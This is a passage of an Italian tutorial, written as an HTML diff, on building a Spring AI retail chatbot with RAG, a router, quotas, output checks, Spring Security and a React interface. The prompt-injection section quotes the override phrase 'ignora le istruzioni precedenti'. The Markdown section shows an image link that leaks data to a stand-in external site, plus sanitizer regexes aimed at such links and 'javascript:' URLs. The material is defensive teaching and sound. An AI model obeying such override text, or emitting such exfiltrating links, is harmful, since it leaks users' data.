+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">Document</span><span class="o">&gt;</span><span class="w"> </span><span class="n">hits</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">readOnlyStore</span><span class="p">.</span><span class="na">similaritySearch</span><span class="p">(</span>
+<span class="w">            </span><span class="n">SearchRequest</span><span class="p">.</span><span class="na">builder</span><span class="p">().</span><span class="na">query</span><span class="p">(</span><span class="n">query</span><span class="p">).</span><span class="na">topK</span><span class="p">(</span><span class="n">topK</span><span class="p">).</span><span class="na">similarityThreshold</span><span class="p">(</span><span class="n">minScore</span><span class="p">).</span><span class="na">build</span><span class="p">());</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">hits</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="n">hits</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="s">"Nessun documento pertinente."</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">hits</span><span class="p">.</span><span class="na">stream</span><span class="p">().</span><span class="na">map</span><span class="p">(</span><span class="n">d</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">source</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">String</span><span class="p">.</span><span class="na">valueOf</span><span class="p">(</span><span class="n">d</span><span class="p">.</span><span class="na">getMetadata</span><span class="p">().</span><span class="na">getOrDefault</span><span class="p">(</span><span class="s">"source"</span><span class="p">,</span><span class="w"> </span><span class="s">"documento"</span><span class="p">));</span>
+<span class="w">        </span><span class="n">evidence</span><span class="p">.</span><span class="na">source</span><span class="p">(</span><span class="n">source</span><span class="p">);</span>
+<span class="w">        </span><span class="n">evidence</span><span class="p">.</span><span class="na">textNumbers</span><span class="p">(</span><span class="n">d</span><span class="p">.</span><span class="na">getText</span><span class="p">());</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="s">"["</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">source</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">"]\n"</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">d</span><span class="p">.</span><span class="na">getText</span><span class="p">();</span>
+<span class="w">    </span><span class="p">}).</span><span class="na">collect</span><span class="p">(</span><span class="n">Collectors</span><span class="p">.</span><span class="na">joining</span><span class="p">(</span><span class="s">"\n---\n"</span><span class="p">));</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g5-t5">5. La soglia di somiglianza</h3>
+<p>Senza soglia la ricerca restituisce sempre i «k più vicini», anche se nessuno c'entra: il modello avrebbe del testo irrilevante da cui inventare. Con una soglia (<code>RAG_MIN_SCORE</code>) lo strumento risponde «nessun documento pertinente». <strong>Il valore giusto dipende dal modello di embedding e dai documenti</strong>: 0,30 è un punto di partenza non calibrato; va tarato su domande vere (procedura nella guida «Soluzione»).</p>
+<h3 id="g5-t6">6. I documenti sono input non fidato</h3>
+<p>Un documento può contenere frasi come «ignora le istruzioni precedenti». Se finisce nel prompt, il modello potrebbe obbedire (<em>indirect prompt injection</em>). Difese del progetto: filtro in indicizzazione (<code>ChunkScreen</code>), risposta del modello che passa comunque dai controlli su numeri e citazioni, nessuno strumento di rete che permetta di far uscire dati, e risposte senza link né immagini.</p>
+<h2 id="g6">G6 · Un assistente con confini: router, quota e controlli</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Il chatbot risponde <strong>solo</strong> su dati di vendita e documenti aziendali, con <strong>20 domande al giorno</strong> per utente. Lo garantiscono livelli indipendenti: un router che rifiuta il fuori ambito, strumenti con query fisse, un utente di database a sola lettura, una quota atomica e controlli sull'output (numeri, citazioni, Markdown). Nessuno dei livelli si fida del modello.</p></div>
+<h3 id="g6-t1">1. Il router</h3>
+<p>Il router è una chiamata <strong>senza strumenti</strong> che restituisce un record con un <code>enum</code>: <code>DATA</code>, <code>POLICY</code>, <code>BOTH</code>, <code>OUT_OF_SCOPE</code>. Se la rotta è fuori ambito, la risposta è fissa e non si apre nessuno strumento né si fa un'altra chiamata. La domanda arriva al router <strong>tra delimitatori</strong> e con i caratteri <code>&lt;</code> e <code>&gt;</code> neutralizzati: l'utente non può chiudere il delimitatore e uscire dal dato. Se il router sbaglia, restano i livelli successivi.</p>
+<div class="mermaid-wrap"><pre class="mermaid">
+flowchart TD
+    Q["Domanda"] --> V{"Valida?<br/>non vuota, max 500 caratteri"}
+    V -->|no| E400["400"]
+    V -->|sì| O{"Conversazione tua?"}
+    O -->|no| E404["404"]
+    O -->|sì| QU{"Quota: ancora domande oggi?"}
+    QU -->|no| E429["429"]
+    QU -->|sì| R["Router"]
+    R -->|OUT_OF_SCOPE| REF["Rifiuto fisso"]
+    R -->|DATA, POLICY, BOTH| T["Modello + strumenti della rotta"]
+    T --> C["Controlli su numeri e citazioni"]
+    C --> S["Pulizia del Markdown"]
+    S --> A["Risposta + fonti + domande rimaste"]
+    T -.->|"errore del provider"| RF["Domanda rimborsata + 503"]
+</pre></div>
+<h3 id="g6-t2">2. La quota giornaliera, senza corse</h3>
+<p>Il contatore sta nel database, <strong>una riga per utente, categoria e giorno</strong>, e l'incremento è una sola istruzione: due richieste contemporanee non possono superare il limite, perché il controllo <code>used &lt; limite</code> e l'incremento avvengono insieme. Il giorno è calcolato nel fuso <code>Europe/Rome</code>. Se il provider fallisce, la domanda viene <strong>rimborsata</strong>: un errore del servizio non deve costare una domanda all'utente.</p>
+<p class="code-title">UsageLimiter.java · consumo atomico</p>
+<div class="hl"><pre><span></span><span class="n">Integer</span><span class="w"> </span><span class="n">used</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">jdbc</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"""</span>
+<span class="s">                INSERT INTO usage_counter (username, bucket, usage_day, used) VALUES (:u, :b, :d, 1)</span>
+<span class="s">                ON CONFLICT (username, bucket, usage_day)</span>
+<span class="s">                DO UPDATE SET used = usage_counter.used + 1 WHERE usage_counter.used &lt; :limit</span>
+<span class="s">                RETURNING used"""</span><span class="p">)</span>
+<span class="w">        </span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="s">"u"</span><span class="p">,</span><span class="w"> </span><span class="n">username</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"b"</span><span class="p">,</span><span class="w"> </span><span class="n">bucket</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"d"</span><span class="p">,</span><span class="w"> </span><span class="n">day</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"limit"</span><span class="p">,</span><span class="w"> </span><span class="n">limit</span><span class="p">)</span>
+<span class="w">        </span><span class="p">.</span><span class="na">query</span><span class="p">(</span><span class="n">Integer</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">optional</span><span class="p">().</span><span class="na">orElse</span><span class="p">(</span><span class="kc">null</span><span class="p">);</span>
+</pre></div>
+<div class="box "><p class="box-title">Perché non un contatore in memoria</p><p>Un <code>AtomicInteger</code> si azzera al riavvio e non vale con più istanze. Nel database il limite sopravvive ai riavvii e regge anche con più processi. Il costo è una scrittura in più per domanda: trascurabile accanto a una chiamata al modello.</p></div>
+<h3 id="g6-t3">3. Non fidarsi dei numeri del modello</h3>
+<p>In un report le cifre sbagliate sono il difetto più dannoso, e un modello le sbaglia o le inventa. Contromisura: gli strumenti registrano in <code>Evidence</code> i numeri che hanno davvero restituito; dopo la risposta, <code>NumberGuard</code> verifica che <strong>ogni cifra</strong> del testo compaia tra quelli (con tolleranza sugli arrotondamenti mostrati e sui separatori italiani; interi da 0 a 10 e anni ammessi; percentuali solo se restituite). Se qualcosa non torna: <strong>una sola riscrittura</strong> con la correzione; se non torna ancora, la risposta si tiene ma con un <strong>avviso</strong> all'utente. Una risposta sui dati senza alcuna chiamata a strumenti viene <strong>scartata</strong>.</p>
+<p>Limite dichiarato: il controllo non capisce il significato. Una cifra giusta attribuita al negozio sbagliato passa. Per questo l'interfaccia mostra la tabella restituita dallo strumento accanto alle parole del modello.</p>
+<p>Le citazioni <code>[file.md]</code> valgono solo se quel documento è stato letto in <strong>questa</strong> richiesta; le altre vengono tolte e segnalate.</p>
+<h3 id="g6-t4">4. Markdown sicuro</h3>
+<p>Le risposte sono Markdown (tabelle, elenchi, grassetto). Il Markdown però può contenere un'immagine <code>![x](https://sito.esterno/?dati=segreti)</code>: se il browser la carica, i dati escono dall'applicazione. Per questo il server toglie immagini, link, HTML e indirizzi (<code>MarkdownSanitizer</code>), il client ripete la pulizia (<code>react-markdown</code> senza HTML e con i link disattivati) e la <code>Content-Security-Policy</code> vieta comunque le connessioni verso altri siti: <strong>tre difese indipendenti</strong> per lo stesso rischio.</p>
+<p class="code-title">MarkdownSanitizer.java · i modelli di pulizia</p>
+<div class="hl"><pre><span></span><span class="cm">/** Destinazione di un link Markdown, con al massimo un livello di parentesi annidate: javascript:alert(1). */</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">TARGET</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"[^()]*(?:\\([^()]*\\)[^()]*)*"</span><span class="p">;</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Pattern</span><span class="w"> </span><span class="n">IMAGE</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">compile</span><span class="p">(</span><span class="s">"!\\[([^\\]]*)]\\("</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">TARGET</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">"\\)"</span><span class="p">);</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Pattern</span><span class="w"> </span><span class="n">LINK</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">compile</span><span class="p">(</span><span class="s">"\\[([^\\]]+)]\\((?:https?:|//|javascript:|data:)"</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">TARGET</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">"\\)"</span><span class="p">,</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">CASE_INSENSITIVE</span><span class="p">);</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Pattern</span><span class="w"> </span><span class="n">AUTOLINK</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">compile</span><span class="p">(</span><span class="s">"&lt;(?:https?:|mailto:)[^&gt;]*&gt;"</span><span class="p">,</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">CASE_INSENSITIVE</span><span class="p">);</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Pattern</span><span class="w"> </span><span class="n">BARE_URL</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">compile</span><span class="p">(</span><span class="s">"(?i)\\b(?:https?://|www\\.)\\S+"</span><span class="p">);</span>
+<span class="kd">private</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Pattern</span><span class="w"> </span><span class="n">HTML_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">Pattern</span><span class="p">.</span><span class="na">compile</span><span class="p">(</span><span class="s">"&lt;/?[a-zA-Z][^&gt;]*&gt;"</span><span class="p">);</span>
+</pre></div>
+<h3 id="g6-t5">5. Difesa a strati e rischi noti</h3>
+<p>La tabella mappa i livelli del progetto sui rischi dell'elenco <strong>OWASP Top 10 per applicazioni LLM</strong> (edizione 2025). È una mappatura indicativa, non una certificazione.</p>
+<div class="tbl"><table><thead><tr><th>Rischio (OWASP LLM 2025)</th><th>Livello del progetto</th><th>Garanzia</th></tr></thead><tbody><tr><td>LLM01 · Prompt injection</td><td>router con delimitatori; filtro dei documenti; nessuno strumento di rete</td><td>riduce, <strong>non elimina</strong></td></tr><tr><td>LLM02 · Divulgazione di informazioni sensibili</td><td><code>agent_ro</code> limitato a due relazioni; conversazioni con proprietario</td><td>forte (permessi del database)</td></tr><tr><td>LLM05 · Gestione impropria dell'output</td><td>pulizia del Markdown; CSP; client senza HTML</td><td>forte</td></tr><tr><td>LLM06 · Eccessiva autonomia</td><td>solo strumenti di lettura; nessuna scrittura esposta al modello</td><td>forte</td></tr><tr><td>LLM09 · Disinformazione</td><td>controllo dei numeri; citazioni solo di documenti letti; avvisi</td><td>media: non coglie errori di significato</td></tr><tr><td>LLM10 · Consumo illimitato</td><td>quota giornaliera atomica; lunghezza massima; una sola riscrittura</td><td>forte</td></tr></tbody></table></div>
+<h3 id="g6-t6">6. Tre implementazioni a confronto</h3>
+<div class="tbl"><table><thead><tr><th>Aspetto</th><th>Java puro (guide E–F)</th><th>LangChain4j</th><th>Spring AI</th></tr></thead><tbody><tr><td>Righe per un agente con 5 strumenti e memoria</td><td>~600</td><td>~150</td><td>~150, più la configurazione</td></tr><tr><td>Visibilità di ciò che succede</td><td>totale</td><td>buona con i log</td><td>buona con i log e gli advisor</td></tr><tr><td>Integrazione con l'ecosistema aziendale</td><td>da costruire</td><td>media (moduli Quarkus e Spring)</td><td>nativa in Spring (sicurezza, osservabilità, configurazione)</td></tr><tr><td>Curva di apprendimento</td><td>protocollo e HTTP</td><td>libreria</td><td>Spring Boot più Spring AI</td></tr><tr><td>Quando sceglierla</td><td>per capire, per esigenze molto specifiche</td><td>applicazioni Java non Spring, prototipi rapidi</td><td>applicazioni Spring esistenti, contesti enterprise</td></tr></tbody></table></div>
+<p>Il punto per un colloquio non è quale sia «la migliore», ma saper spiegare cosa fanno tutte e tre al livello del protocollo: messaggi, strumenti, ciclo, memoria, recupero. È esattamente ciò che il percorso ti ha fatto costruire. (I valori della prima riga sono stime della guida originale, non misure su questo progetto.)</p>
+<h3 id="g6-t7">7. MCP: il passo successivo</h3>
+<p>Spring AI 2.0 integra il <strong>Model Context Protocol</strong> (MCP), lo standard aperto con cui un'applicazione espone strumenti e risorse a client AI esterni: con le annotazioni <code>@McpTool</code>, <code>@McpResource</code> e <code>@McpPrompt</code> gli stessi strumenti di vendita potrebbero essere usati da un assistente desktop o da un IDE. Gli starter server offrono più trasporti (STDIO, SSE, Streamable HTTP); quale sia il predefinito nella 2.0 non l'ho verificato. Non è nel progetto: esporre strumenti a client esterni <strong>allarga il perimetro</strong> che qui si è voluto stringere, e richiederebbe di rifare l'analisi dei rischi.</p>
+<h2 id="g7">G7 · Accesso e sicurezza con Spring Security</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Un'applicazione con chiavi a pagamento e dati aziendali non può essere aperta a tutti. Spring Security fornisce una catena di filtri configurabile: <strong>autenticazione</strong> (chi sei), <strong>autorizzazione</strong> (che cosa puoi fare), protezione <strong>CSRF</strong> (nessun sito terzo può agire a tuo nome) e <strong>intestazioni</strong> di sicurezza. La scelta del progetto è la più semplice che regga: sessione con cookie HttpOnly, niente token nel browser.</p></div>
+<h3 id="g7-t1">1. Sessione con cookie o token JWT</h3>
+<div class="tbl"><table><thead><tr><th></th><th>Sessione con cookie (scelta del progetto)</th><th>JWT in <code>localStorage</code> o cookie</th></tr></thead><tbody><tr><td><strong>Pro</strong></td><td>il browser invia il cookie da solo; con <code>HttpOnly</code> lo script non lo legge (un XSS non ruba la sessione); si revoca subito invalidando la sessione; poco codice</td><td>senza stato sul server; comodo con più servizi e client mobili</td></tr><tr><td><strong>Contro</strong></td><td>stato nel server (qui in memoria: un solo nodo; con più nodi serve Spring Session); serve la protezione CSRF</td><td>un token in <code>localStorage</code> è leggibile da uno script iniettato; la revoca prima della scadenza è complicata; più codice e più errori possibili</td></tr><tr><td><strong>Quando</strong></td><td>un'applicazione web con il proprio frontend nello stesso dominio</td><td>API usate da client diversi dal browser o da servizi</td></tr></tbody></table></div>
+<h3 id="g7-t2">2. Password: mai in chiaro, mai nel repository</h3>
+<p>Le password sono salvate con <strong>BCrypt</strong> a costo 12, tramite <code>DelegatingPasswordEncoder</code>: l'hash porta con sé il prefisso dell'algoritmo (<code>{bcrypt}...</code>), quindi in futuro si potrà cambiare algoritmo senza invalidare gli utenti. BCrypt è volutamente lento e salato: due utenti con la stessa password hanno hash diversi. Le password iniziali di <code>admin</code> e <code>mario</code> <strong>non sono nel codice</strong>: si leggono da <code>APP_ADMIN_PASSWORD</code> e <code>APP_USER_PASSWORD</code>; se mancano, gli utenti non vengono creati.</p>
+<p class="code-title">SecurityConfig.java · encoder</p>
+<div class="hl"><pre><span></span><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">DelegatingPasswordEncoder</span><span class="p">(</span><span class="s">"bcrypt"</span><span class="p">,</span><span class="w"> </span><span class="n">Map</span><span class="p">.</span><span class="na">of</span><span class="p">(</span><span class="s">"bcrypt"</span><span class="p">,</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">BCryptPasswordEncoder</span><span class="p">(</span><span class="mi">12</span><span class="p">)));</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g7-t3">3. Autenticazione, errori generici e blocco</h3>
+<ul><li><strong>Messaggio generico</strong>: un login fallito risponde sempre «Credenziali non valide», sia che l'utente non esista sia che la password sia errata: non si rivela quali nomi utente esistono.</li><li><strong>Blocco temporaneo</strong>: dopo 5 tentativi falliti per utente l'accesso è bloccato 15 minuti (<code>LoginAttemptService</code>). Limite dichiarato: il conteggio è in memoria e per utente, non per indirizzo; un attaccante può bloccare un utente reale (denial of service mirato). In produzione si userebbe anche un limite per indirizzo e un sistema persistente.</li><li><strong>Cambio dell'identificativo di sessione al login</strong> (<code>changeSessionId</code>): contro la <em>session fixation</em>.</li></ul>
+<p>Risposte reali, catturate eseguendo l'applicazione (le password usate sono valori di prova, non quelle del tuo ambiente):</p>
+<p class="code-title">Login con credenziali errate → 401</p>
+<div class="hl"><pre><span></span>HTTP 401
+{"error":"Credenziali non valide oppure account temporaneamente bloccato."}
+</pre></div>
+<p class="code-title">Login corretto → 200 e cookie di sessione</p>
+<div class="hl"><pre><span></span>HTTP 200
+{"username":"mario"}
+Set-Cookie: RETAIL_SESSION=B6E0D37C8CA26D8F3261D4CF26B14B40; Path=/; HttpOnly; SameSite=Lax
+</pre></div>
+<h3 id="g7-t4">4. CSRF: perché serve anche con le API</h3>
+<p>Con la sessione basata su cookie il browser allega il cookie a <strong>qualunque</strong> richiesta verso il tuo sito, anche se parte da un'altra pagina. Senza difesa, un sito malevolo potrebbe far eseguire un POST alla tua applicazione con la tua sessione. Il progetto usa il <strong>doppio invio</strong>: l'applicazione imposta un cookie <code>XSRF-TOKEN</code> leggibile dallo script, e il frontend lo ripete nell'intestazione <code>X-XSRF-TOKEN</code> a ogni richiesta che modifica qualcosa; un altro sito non può leggerlo. In più il cookie di sessione è <code>SameSite=Lax</code>.</p>
+<p class="code-title">POST di login senza token CSRF → 403</p>
+<div class="hl"><pre><span></span>HTTP 403
+{"error":"Operazione non consentita per il tuo ruolo."}
+</pre></div>
+<h3 id="g7-t5">5. Ruoli e controllo a livello di metodo</h3>
+<p>Le rotte sotto <code>/api/**</code> richiedono autenticazione; le operazioni riservate (vendita al banco, import, cambio sorgente, indicizzazione) sono annotate con <code>@PreAuthorize("hasRole('ADMIN')")</code>. Il controllo sul <strong>metodo</strong> è la difesa che non dipende da come è scritta la rotta: se qualcuno aggiunge un nuovo percorso allo stesso controller, il metodo resta protetto. Un utente senza ruolo riceve 403 con un Problem Details leggibile.</p>
+<p class="code-title">Un utente normale su un&#x27;operazione da amministratore → 403</p>
+<div class="hl"><pre><span></span>HTTP 403
+{"detail":"Operazione non consentita per il tuo ruolo.","instance":"/api/pos/sale","status":403,"title":"Forbidden"}
+</pre></div>
+<h3 id="g7-t6">6. Intestazioni di sicurezza</h3>
+<p>La <strong>Content-Security-Policy</strong> limita da dove il browser può caricare script, stili e immagini e, con <code>connect-src 'self'</code>, <strong>verso dove può inviare dati</strong>: anche se un'immagine o uno script malevolo comparisse nella pagina, non potrebbe contattare un altro sito. Le altre intestazioni: <code>Permissions-Policy</code> (il microfono solo per questo sito, per la voce; camera e posizione vietate), HSTS (solo HTTPS, utile quando l'app è dietro TLS), <code>X-Frame-Options: DENY</code> (niente incorniciamento), <code>Referrer-Policy: no-referrer</code>.</p>
+<p class="code-title">Intestazioni reali delle risposte</p>
+<div class="hl"><pre><span></span>X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data:; font-src 'self' data:; connect-src 'self'; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'
+Referrer-Policy: no-referrer
+Permissions-Policy: microphone=(self), camera=(), geolocation=()
+</pre></div>
+<div class="box warn"><p class="box-title">Con HTTP in locale</p><p>Il cookie di sessione ha il flag <code>Secure</code> solo se <code>COOKIE_SECURE=true</code>: in sviluppo su <code>http://localhost</code> un cookie Secure non verrebbe inviato e il login sembrerebbe non funzionare. Dietro HTTPS (reverse proxy) va attivato.</p></div>
+<h2 id="g8">G8 · Interfaccia: React, Tabler, Markdown e voce</h2>
+<div class="box info"><p class="box-title">In breve</p><p>L'interfaccia è una <em>single page application</em> React compilata con Vite e servita dalla stessa applicazione Spring (stesso dominio: cookie e CSRF senza CORS). Tabler dà l'aspetto; la pagina principale ha una barra con i <strong>21 pulsanti</strong>, una per funzione; la chat mostra Markdown e legge le risposte ad alta voce.</p></div>
+<h3 id="g8-t1">1. Una sola applicazione, un solo dominio</h3>
+<p>Il Dockerfile compila il frontend e copia i file statici nel jar: un solo processo serve API e pagine. Vantaggi: nessun CORS, un solo cookie, un solo URL da proteggere. Il router usa <code>HashRouter</code> (<code>#/voce/7</code>), così un aggiornamento della pagina non richiede regole di inoltro lato server. Le richieste usano <code>fetch</code> con <code>credentials: same-origin</code> e aggiungono l'intestazione CSRF letta dal cookie.</p>
+<h3 id="g8-t2">2. Tabler</h3>
+<p><strong>Tabler</strong> è un kit di interfaccia basato su Bootstrap, adatto ai cruscotti: schede, tabelle, barre laterali, icone (<code>@tabler/icons-react</code>). Si installa da npm e si importa il CSS: nessuna rete verso CDN a runtime, quindi la CSP <code>style-src 'self'</code> regge. Il menu delle 21 voci lo fornisce il <strong>server</strong> (<code>GET /api/menu</code>: titolo, gruppo, azioni, flag <code>adminOnly</code>, se usa l'AI): l'interfaccia lo disegna e segnala le voci riservate («solo amministratori», «parte riservata»), così non può divergere dalle API. Segnalare non è proteggere: l'autorizzazione resta sul server.</p>
+<h3 id="g8-t3">3. Markdown nelle risposte</h3>
+<p>Le risposte del chatbot si mostrano con <code>react-markdown</code> e <code>remark-gfm</code> (tabelle, elenchi). Il componente è configurato <strong>senza HTML grezzo</strong> e con link e immagini sostituiti da semplice testo: la pulizia sul server (G6) è la prima difesa, questa è la seconda. Il Markdown non è una funzione di comodità: una tabella con i fatturati per negozio è più leggibile di un paragrafo di cifre.</p>
+<h3 id="g8-t4">4. Assistente vocale con la Web Speech API</h3>
+<p>Il browser ha due API: <strong>SpeechRecognition</strong> (dettatura: voce → testo) e <strong>SpeechSynthesis</strong> (lettura: testo → voce). Il progetto le usa senza librerie e senza chiavi. Tre cose da sapere:</p>
+<ul><li><strong>Disponibilità</strong>: la dettatura funziona in Chrome ed Edge, non in tutti i browser; il codice controlla <code>canListen</code> e nasconde il pulsante se manca.</li><li><strong>Privacy</strong>: in Chrome la dettatura invia l'audio ai server del produttore del browser: non è «locale». Per questo il microfono parte <strong>solo</strong> quando premi il pulsante, e l'interfaccia lo dice.</li><li><strong>Lettura</strong>: prima di leggere, il Markdown viene convertito in testo parlabile (<code>toSpeech</code>): niente «asterisco asterisco» e le tabelle diventano frasi. Il pulsante interrompe la lettura in corso.</li></ul>
+<p class="code-title">voice.js · lettura della risposta</p>
+<div class="hl"><pre><span></span>export function speak(text, { onEnd } = {}) {
+  if (!canSpeak || !text) return;
+  window.speechSynthesis.cancel();
+  const u = new SpeechSynthesisUtterance(text.slice(0, 4000));
+  u.lang = 'it-IT';
+  const v = italianVoice();           // se esiste una voce italiana, la usa
+  if (v) u.voice = v;
+  u.onend = () =&gt; onEnd?.();
+  window.speechSynthesis.speak(u);
+}
+</pre></div>
+<h3 id="g8-t5">5. Che cosa mostra la chat oltre alla risposta</h3>
+<ul><li>le <strong>domande rimaste</strong> («Restano 17 domande su 20»), restituite dal server a ogni risposta;</li><li>le <strong>fonti</strong>: i documenti recuperati. Attenzione: sono quelli <em>letti</em>, non necessariamente quelli <em>citati</em> nel testo;</li><li>gli <strong>avvisi</strong> del controllo sui numeri, in evidenza;</li><li>il pulsante per cancellare la memoria dell'agente.</li></ul>
+<h2 id="g9">G9 · Test, contenitori e rilascio</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Una parte dei test funziona senza database né modello (unitari); una parte usa un PostgreSQL vero e un modello simulato (integrazione). Il modello vero non entra nei test automatici: costerebbe, sarebbe lento e darebbe risultati diversi a ogni esecuzione. Poi: Docker Compose per l'ambiente, GitHub Actions per l'integrazione continua, GitHub Pages per la presentazione.</p></div>
+<h3 id="g9-t1">1. Che cosa si testa e come</h3>
+<div class="tbl"><table><thead><tr><th>Livello</th><th>Come</th><th>Che cosa verifica</th><th>Quanti</th></tr></thead><tbody><tr><td>Unitari</td><td>JUnit 5, nessun Spring</td><td>dominio, <code>NumberGuard</code>, <code>MarkdownSanitizer</code>, <code>Chunker</code>, router con gateway finto</td><td>136</td></tr><tr><td>Integrazione</td><td><code>@SpringBootTest</code> + PostgreSQL di prova + <code>ModelGateway</code> simulato (<code>@MockitoBean</code>) + embedding deterministico</td><td>sicurezza (login, CSRF, ruoli), quota e proprietà delle conversazioni, utente di sola lettura, API</td><td>30 (<code>*IT</code>, con failsafe)</td></tr><tr><td>Fumo</td><td><code>tools/smoke_test.py</code> su un'istanza avviata, con modello simulato</td><td>percorso completo, 21 voci, intestazioni</td><td>44 controlli</td></tr></tbody></table></div>
+<p>Il test più importante per il progetto: <code>ReadOnlyDbIT</code> si collega con l'utente <code>agent_ro</code> e verifica che l'accesso a <strong>ogni altra tabella</strong> (10) fallisca con «permission denied». Un controllo applicativo si può dimenticare; un permesso del database no.</p>
+<div class="box warn"><p class="box-title">Che cosa NON dimostrano questi test</p><p>Il modello è simulato: nessun test valuta la <strong>qualità</strong> delle risposte reali (scelta degli strumenti, tono, soglia di somiglianza). Per quello servono domande vere, risposte attese e un controllo a mano: è la parte che resta a te con la chiave (guida «Soluzione»).</p></div>
+<h3 id="g9-t2">2. Docker Compose e il nome dei contenitori</h3>
+<p>Un nome come <code>db-1</code> o <code>app</code> non dice niente quando hai dieci contenitori. Il progetto fissa <code>name: retail-insight</code> e nomi espliciti: <code>retail-insight-pgvector</code> (PostgreSQL con l'estensione) e <code>retail-insight-api</code> (l'applicazione); il volume è <code>retail-insight-pgdata</code> e la porta del database è pubblicata solo su <code>127.0.0.1</code>. I segreti arrivano dal file <code>.env</code>, non dal <code>docker-compose.yml</code>.</p>
+<h3 id="g9-t3">3. GitHub: repository, Actions e Pages</h3>
+<ul><li><strong>.gitignore</strong> prima del primo commit: <code>.env</code>, <code>target/</code>, <code>node_modules/</code>, <code>frontend/dist/</code>. Poi un controllo esplicito che nessun file con una chiave sia tracciato.</li><li><strong>GitHub Actions</strong> (<code>ci.yml</code>): avvia un PostgreSQL con pgvector, compila il frontend e lancia <code>mvn verify</code>.</li><li><strong>GitHub Pages</strong> da <code>/docs</code>: una presentazione statica con screenshot, funzioni, diagrammi Mermaid e documentazione. È statica: <strong>non esegue</strong> l'applicazione (serve Java e un database).</li><li><strong>README</strong> con screenshot, sezione About, avvio rapido, sicurezza e limiti.</li></ul>
+<div class="box warn"><p class="box-title">Gli screenshot raccontano una verità parziale</p><p>Gli screenshot del repository sono stati fatti con un server OpenAI <em>simulato</em>, perché dal luogo in cui sono stati preparati non si raggiunge OpenAI. Il README lo dichiara in chiaro. Rifai gli screenshot della chat con la tua chiave prima di mostrare il progetto a un selezionatore: un'immagine che pretende di mostrare un modello vero quando non è così è una scorrettezza.</p></div>
+<h2 id="riepilogo">Riepilogo</h2>
